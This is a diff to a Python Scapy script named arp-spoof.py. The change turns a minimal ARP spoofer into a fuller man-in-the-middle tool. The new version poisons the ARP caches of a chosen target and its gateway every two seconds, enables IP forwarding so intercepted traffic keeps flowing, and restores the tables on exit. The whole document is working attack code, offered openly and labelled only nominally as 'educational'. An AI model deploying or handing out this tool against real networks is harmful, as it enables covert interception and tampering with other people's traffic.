@@ -1,59 +1,131 @@
-#!/usr/bin/python3 
-from scapy.all import *
-import argparse as argp 
-import time, sys 
+#!/usr/local/bin/python
 
-parser = argp.ArgumentParser(prog="ArpSpr", description="ARP Spoof Attacker")
-parser.add_argument("t", help="Target IP (IPv4 Only)")
-parser.add_argument("g", help="Gateway IP Address")
+import argparse
+import os
+import sys
+import time
 
 try:
-    args = parser.parse_args()
-except AttributeError as err:
-    print(f"[*] - {err}\nEnter the TargetIP/GateWayIP Address")
-    sys.exit(0)
+    from scapy.all import ARP, Ether, conf, sendp, srp
+except ImportError:
+    print("[!] - Scapy is not installed. Install it with: pip install scapy")
+    sys.exit(1)
 
-target_ip = args.t 
-gateway_ip = args.g 
+
+SPOOF_INTERVAL = 2
+RESTORE_COUNT = 5
+SRP_TIMEOUT = 3
+
+
+def require_root():
+    if os.geteuid() != 0:
+        print("[!] - This tool must be run as root (sudo).")
+        sys.exit(1)
+
+
+def enable_ip_forward():
+    try:
+        with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
+            f.write("1\n")
+        print("[*] - IP forwarding enabled.")
+    except OSError as e:
+        print(f"[!] - Failed to enable IP forwarding: {e}")
+        print("      Run manually: echo 1 | sudo tee /proc/sys/net/ipv4/ip_forward")
+        sys.exit(1)
+
+
+def disable_ip_forward():
+    try:
+        with open("/proc/sys/net/ipv4/ip_forward", "w") as f:
+            f.write("0\n")
+        print("[*] - IP forwarding reset to 0.")
+    except OSError:
+        pass
+
 
 def get_mac(ip):
     packet = Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip)
-    ans, uans = srp(packet, verbose=False)
+    try:
+        ans, _ = srp(packet, timeout=SRP_TIMEOUT, verbose=False)
+    except PermissionError:
+        print("[!] - Permission denied.")
+        sys.exit(1)
+    except OSError as e:
+        print(f"[!] - Network error: {e}")
+        sys.exit(1)
 
     if not ans:
         return None
-
     return ans[0][1].hwsrc
 
+
 def spoof(target_ip, target_mac, spoof_ip):
-    packet = ARP(pdst=target_ip, hwdst=target_mac, psrc=spoof_ip, op=2)
-    ans = send(packet, verbose=False)
-    return ans
+    packet = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=spoof_ip)
+    sendp(packet, verbose=False)
+
 
 def restore(dst_ip, dst_mac, src_ip, src_mac):
-    send(ARP(op=2, pdst=dst_ip, hwdst=dst_mac,
-             psrc=src_ip, hwsrc=src_mac),
-         count=4, verbose=False)
+    packet = ARP(op=2, pdst=dst_ip, hwdst=dst_mac, psrc=src_ip, hwsrc=src_mac)
+    sendp(packet, count=RESTORE_COUNT, inter=0.2, verbose=False)
 
-if __name__ == "__main__":
-    gateway_mac = get_mac(gateway_ip)
+
+def main():
+    parser = argparse.ArgumentParser(
+        prog="arp-spoof.py",
+        description="Educational ARP Spoofing tool (IPv4 only). "
+                    "For authorized use only.",
+    )
+    parser.add_argument("t", help="Target IP address (IPv4)")
+    parser.add_argument("g", help="Gateway IP address")
+    parser.add_argument(
+        "--no-forward",
+        action="store_true",
+        help="Do not enable IP forwarding (the victim will lose internet connectivity)",
+    )
+
+    args = parser.parse_args()
+
+    require_root()
+
+    target_ip = args.t
+    gateway_ip = args.g
+
+    print(f"[*] - Target  : {target_ip}")
+    print(f"[*] - Gateway : {gateway_ip}")
+
     target_mac = get_mac(target_ip)
+    gateway_mac = get_mac(gateway_ip)
 
-    if not gateway_mac or not target_mac:
-        print("[0] ERR; Failed to obtain MAC Address")
-        sys.exit(0)
+    if not target_mac:
+        print(f"[!] - Failed to obtain MAC for target ({target_ip})")
+        sys.exit(1)
+    if not gateway_mac:
+        print(f"[!] - Failed to obtain MAC for gateway ({gateway_ip})")
+        sys.exit(1)
+
+    print(f"[*] - Target MAC  : {target_mac}")
+    print(f"[*] - Gateway MAC : {gateway_mac}")
+
+    if not args.no_forward:
+        enable_ip_forward()
 
     try:
-        print("[*] Attacking.. ")
+        print("[*] - Starting attack... Press Ctrl+C to stop.")
         while True:
-            spoof(target_ip,  target_mac,  gateway_ip)
+            spoof(target_ip, target_mac, gateway_ip)
             spoof(gateway_ip, gateway_mac, target_ip)
-            print("[*] ARP Spoof packet sent")
-            time.sleep(2)
+            print("[*] - ARP Spoof packets sent")
+            time.sleep(SPOOF_INTERVAL)
 
     except KeyboardInterrupt:
-        print("\n[!] Restoring...")
-        restore(target_ip,  target_mac,  gateway_ip, gateway_mac)
-        restore(gateway_ip, gateway_mac, target_ip,  target_mac)
-        print("[+] Done.")
+        print("\n[!] - Stopping attack... Restoring ARP tables")
+        restore(target_ip, target_mac, gateway_ip, gateway_mac)
+        restore(gateway_ip, gateway_mac, target_ip, target_mac)
+        if not args.no_forward:
+            disable_ip_forward()
+        print("[+] - Restore completed successfully.")
+        sys.exit(0)
 
+
+if __name__ == "__main__":
+    main()
